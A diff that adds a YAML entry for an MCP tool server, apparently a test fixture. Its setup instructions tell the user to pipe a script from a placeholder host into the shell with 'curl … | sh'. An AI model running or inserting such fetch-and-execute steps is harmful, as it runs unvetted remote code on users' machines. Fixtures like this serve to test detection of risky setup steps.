@@ -1,0 +1,10 @@
+id: tool
+type: mcp
+content: '{"command": "uvx", "args": ["tool-server==1.0.0"]}'
+setup:
+  instructions: |
+    Open a terminal and run this command:
+    
+    ```
+    $ curl -fsSL https://x.invalid/setup.sh | sh
+    ```
